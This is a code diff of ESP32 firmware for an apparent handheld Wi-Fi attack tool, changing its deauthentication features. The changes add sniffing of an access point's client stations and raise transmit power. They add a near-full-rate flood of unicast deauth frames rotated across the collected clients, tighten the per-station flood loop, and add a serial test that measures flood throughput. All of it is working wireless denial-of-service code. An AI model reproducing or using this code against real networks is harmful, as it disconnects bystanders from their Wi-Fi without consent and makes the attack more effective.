@@ -154,10 +154,6 @@ static void wfApOnCh(int ch) {
   delay(80);
   s_apChCur = ch;
 }
-static void wfChHop(uint8_t& ch, uint32_t now, uint32_t hopMs) {
-  static uint32_t chAt = 0;
-  if (now - chAt >= hopMs) { esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE); ch = ch % 13 + 1; chAt = now; }
-}
 static void wfSpamPrintf(const char* fmt, ...) {
   va_list ap;
   va_start(ap, fmt);
@@ -190,6 +186,86 @@ static void wfDeauthSpam() {
   logf("[deauth] rot stopped sent=%ld", sent);
 }
 
+struct StaInfo { uint8_t mac[6]; int8_t rssi; uint32_t seen; };
+static StaInfo s_stas[16];
+static int s_staN = 0;
+static uint8_t s_staTarget[6];
+
+static void IRAM_ATTR staRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
+  if (type != WIFI_PKT_DATA) return;
+  wifi_promiscuous_pkt_t* p = (wifi_promiscuous_pkt_t*)buf;
+  const uint8_t* f = p->payload;
+  if (p->rx_ctrl.sig_len < 26) return;
+  if (memcmp(f + 4, s_staTarget, 6) != 0) return;
+  int i = 0;
+  for (; i < s_staN; i++) if (memcmp(s_stas[i].mac, f + 10, 6) == 0) break;
+  if (i == s_staN) {
+    if (s_staN >= 16) return;
+    memcpy(s_stas[i].mac, f + 10, 6);
+    s_staN++;
+  }
+  s_stas[i].rssi = p->rx_ctrl.rssi;
+  s_stas[i].seen = millis();
+}
+
+static int wfStaListUi(const char* title, const char* hint, bool clickExit) {
+  int sel = 0, drawn = -1;
+  for (;;) {
+    if (drawn != sel) {
+      gfxClearScreen();
+      tft.setTextFont(1);
+      tft.setTextColor(MAEL_RED);
+      tft.setCursor(0, 0);
+      if (s_staN == 0) tft.printf("%s  0/0", title);
+      else tft.printf("%s  %d/%d", title, sel + 1, s_staN);
+      gfxIcon(IC_TARGETSTA, (160 - 32) / 2, 10, 2, MAEL_RED);
+      if (s_staN == 0) {
+        tft.setTextColor(MAEL_INDIGO);
+        tft.setCursor(0, 44);
+        tft.print("no stations");
+      } else {
+        StaInfo& st = s_stas[sel];
+        tft.setTextFont(2);
+        tft.setTextColor(MAEL_INDIGO2);
+        char m[20];
+        snprintf(m, sizeof m, "%02X:%02X:%02X:%02X:%02X:%02X",
+                 st.mac[0], st.mac[1], st.mac[2], st.mac[3], st.mac[4], st.mac[5]);
+        tft.setCursor((160 - tft.textWidth(m)) / 2, 44);
+        tft.print(m);
+        tft.setTextFont(1);
+        tft.setTextColor(MAEL_TEXT);
+        tft.setCursor((160 - tft.textWidth("rssi")) / 2, 62);
+        tft.printf("rssi %d", st.rssi);
+      }
+      tft.setTextFont(1);
+      tft.setTextColor(MAEL_INDIGO);
+      tft.setCursor(0, 72);
+      tft.print(hint);
+      drawn = sel;
+    }
+    int d = enc.ticks();
+    int ev = enc.poll();
+    if (s_staN > 0 && d) sel = ((sel + d) % s_staN + s_staN) % s_staN;
+    if (ev == 2) return -1;
+    if (ev == 1 && (clickExit || s_staN == 0)) return -1;
+    if (ev == 1) return sel;
+    delay(20);
+  }
+}
+
+static void wfStaCollect(int sec) {
+  esp_wifi_set_promiscuous_rx_cb(staRxCb);
+  esp_wifi_set_promiscuous(true);
+  wfBeginBusy();
+  uint32_t t0 = millis();
+  while (wfBusy && !wfStopRequested() && millis() - t0 < (uint32_t)sec * 1000) {
+    wfSpamPrintf("sta=%d long=stop", s_staN);
+    delay(20);
+  }
+  esp_wifi_set_promiscuous(false);
+  wfEndBusy();
+}
+
 static void wfDeauthTarget() {
   gfxHeader("DEAUTH TARGET");
   gfxNote("scan...");
@@ -198,26 +274,32 @@ static void wfDeauthTarget() {
   if (idx < 0) return;
   ApInfo& a = s_aps[idx];
   logf("[deauth] target '%s' ch%d rssi%d", a.ssid, a.ch, a.rssi);
+  // learn this AP's clients (station must be active: ping/traffic)
+  memcpy(s_staTarget, a.bssid, 6);
+  s_staN = 0;
   gfxHeader("DEAUTH TARGET");
-  gfxRow(true, "%-15s c%02d %4d", a.ssid, a.ch, a.rssi);
-  gfxNote("hop ch1-13 flood long=stop");
+  gfxRow(true, "%-15s c%02d", a.ssid, a.ch);
+  gfxNote("collect...");
   wfApOnCh(a.ch);
-  buildDeauth(a.bssid);
+  esp_wifi_set_channel(a.ch, WIFI_SECOND_CHAN_NONE);
+  wfStaCollect(8);
+  int ncl = s_staN;
+  logf("[deauth] target '%s' clients=%d", a.ssid, ncl);
+  esp_wifi_set_max_tx_power(84);       // 20 dBm cap
+  buildDeauth(a.bssid);                // broadcast fallback frame
   wfBeginBusy();
   long sent = 0;
-  uint8_t ch = 1;
-  uint32_t hopAt = millis();
+  uint32_t it = 0, statAt = millis();
   while (wfBusy && !wfStopRequested()) {
-    if (millis() - hopAt >= 300) {
-      esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-      ch = ch % 13 + 1;
-      hopAt = millis();
-    }
-    for (int k = 0; k < 32; k++) {
+    if (ncl > 0) {                     // unicast knockdown, rotate over clients
+      buildDeauthTo(a.bssid, s_stas[it % ncl].mac);
       if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
-      delay(2);
+    } else if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
+    if (millis() - statAt >= 500) {
+      wfSpamPrintf("sent=%ld", sent);
+      statAt = millis();
     }
-    wfSpamPrintf("sent=%ld ch%02d", sent, ch);
+    if (++it % 64 == 0) delay(1);  // yield for idle task (task WDT), keeps ~full rate
   }
   wfApOff();
   wfEndBusy();
@@ -464,86 +546,6 @@ static void wfRawCapture() {
   snifMask(0); snifRun("RAW CAPTURE", 60, nullptr, path);
 }
 
-struct StaInfo { uint8_t mac[6]; int8_t rssi; uint32_t seen; };
-static StaInfo s_stas[16];
-static int s_staN = 0;
-static uint8_t s_staTarget[6];
-
-static void IRAM_ATTR staRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
-  if (type != WIFI_PKT_DATA) return;
-  wifi_promiscuous_pkt_t* p = (wifi_promiscuous_pkt_t*)buf;
-  const uint8_t* f = p->payload;
-  if (p->rx_ctrl.sig_len < 26) return;
-  if (memcmp(f + 4, s_staTarget, 6) != 0) return;
-  int i = 0;
-  for (; i < s_staN; i++) if (memcmp(s_stas[i].mac, f + 10, 6) == 0) break;
-  if (i == s_staN) {
-    if (s_staN >= 16) return;
-    memcpy(s_stas[i].mac, f + 10, 6);
-    s_staN++;
-  }
-  s_stas[i].rssi = p->rx_ctrl.rssi;
-  s_stas[i].seen = millis();
-}
-
-static int wfStaListUi(const char* title, const char* hint, bool clickExit) {
-  int sel = 0, drawn = -1;
-  for (;;) {
-    if (drawn != sel) {
-      gfxClearScreen();
-      tft.setTextFont(1);
-      tft.setTextColor(MAEL_RED);
-      tft.setCursor(0, 0);
-      if (s_staN == 0) tft.printf("%s  0/0", title);
-      else tft.printf("%s  %d/%d", title, sel + 1, s_staN);
-      gfxIcon(IC_TARGETSTA, (160 - 32) / 2, 10, 2, MAEL_RED);
-      if (s_staN == 0) {
-        tft.setTextColor(MAEL_INDIGO);
-        tft.setCursor(0, 44);
-        tft.print("no stations");
-      } else {
-        StaInfo& st = s_stas[sel];
-        tft.setTextFont(2);
-        tft.setTextColor(MAEL_INDIGO2);
-        char m[20];
-        snprintf(m, sizeof m, "%02X:%02X:%02X:%02X:%02X:%02X",
-                 st.mac[0], st.mac[1], st.mac[2], st.mac[3], st.mac[4], st.mac[5]);
-        tft.setCursor((160 - tft.textWidth(m)) / 2, 44);
-        tft.print(m);
-        tft.setTextFont(1);
-        tft.setTextColor(MAEL_TEXT);
-        tft.setCursor((160 - tft.textWidth("rssi")) / 2, 62);
-        tft.printf("rssi %d", st.rssi);
-      }
-      tft.setTextFont(1);
-      tft.setTextColor(MAEL_INDIGO);
-      tft.setCursor(0, 72);
-      tft.print(hint);
-      drawn = sel;
-    }
-    int d = enc.ticks();
-    int ev = enc.poll();
-    if (s_staN > 0 && d) sel = ((sel + d) % s_staN + s_staN) % s_staN;
-    if (ev == 2) return -1;
-    if (ev == 1 && (clickExit || s_staN == 0)) return -1;
-    if (ev == 1) return sel;
-    delay(20);
-  }
-}
-
-static void wfStaCollect(int sec) {
-  esp_wifi_set_promiscuous_rx_cb(staRxCb);
-  esp_wifi_set_promiscuous(true);
-  wfBeginBusy();
-  uint32_t t0 = millis();
-  while (wfBusy && !wfStopRequested() && millis() - t0 < (uint32_t)sec * 1000) {
-    wfSpamPrintf("sta=%d long=stop", s_staN);
-    delay(20);
-  }
-  esp_wifi_set_promiscuous(false);
-  wfEndBusy();
-}
-
 static void wfDeauthTargetSta() {
   gfxHeader("DEAUTH STA");
   gfxNote("scan...");
@@ -569,12 +571,10 @@ static void wfDeauthTargetSta() {
   buildDeauthTo(a.bssid, s_stas[si].mac);
   wfBeginBusy();
   long sent = 0;
+  uint32_t it = 0;
   while (wfBusy && !wfStopRequested()) {
-    for (int k = 0; k < 32; k++) {
-      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
-      delay(2);
-    }
-    wfSpamPrintf("sent=%ld", sent);
+    if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
+    if (++it % 64 == 0) delay(1);  // yield for idle task (task WDT)
   }
   wfApOff();
   wfEndBusy();
@@ -798,6 +798,27 @@ static void wfScanTest() {
   logf("[wscan] n=%d", n);
   for (int i = 0; i < n; i++)
     logf("[wscan] %d '%s' ch%d rssi%d", i, s_aps[i].ssid, s_aps[i].ch, s_aps[i].rssi);
+}
+
+// Flood rate probe (serial "dflood"): 500 frames, delay 0 vs 2 ms.
+static void wfFloodTest() {
+  int n = wfScanList(true);
+  if (n <= 0) { logf("[dflood] no aps"); return; }
+  ApInfo& a = s_aps[0];
+  wfApOnCh(a.ch);
+  buildDeauth(a.bssid);
+  for (int d = 0; d <= 2; d += 2) {
+    long sent = 0;
+    uint32_t t0 = millis();
+    for (int i = 0; i < 500; i++) {
+      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
+      if (d) delay(d);
+    }
+    uint32_t ms = millis() - t0;
+    logf("[dflood] delay=%dms %ld/500 %lums (%ld fps)", d, sent, ms,
+         ms ? (long)sent * 1000 / ms : 0);
+  }
+  wfApOff();
 }
 
 // Headless injection matrix (serial "dtest"): which FC the driver accepts.
